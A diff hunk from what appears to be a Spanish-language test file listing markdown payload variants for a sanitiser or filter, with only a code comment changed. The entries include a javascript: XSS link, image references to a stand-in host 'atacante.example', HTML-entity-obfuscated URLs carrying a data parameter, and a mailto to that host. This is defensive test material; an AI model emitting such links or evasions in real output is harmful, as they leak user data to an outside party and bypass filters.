@@ -53,7 +53,7 @@ VARIANTES = {
     "javascript:": "[a](javascript:alert(1))",
     "referencia en el nivel superior": "![x][r]\n\n[r]: //atacante.example/p.png",
     "destino en la línea siguiente": "![x][r]\n\n[r]:\n  //atacante.example/p.png",
-    # Revisión del 102: la entidad en el esquema (no en los dos puntos) y más esquemas
+    # La entidad en el esquema (no en los dos puntos) y más esquemas
     "entidad en el esquema": "Mira h&#116;tps://atacante.example/?d=776",
     "entidad en el www": "Mira &#119;ww.atacante.example/?d=1",
     "mailto": "Escribe a mailto:datos@atacante.example?subject=776",
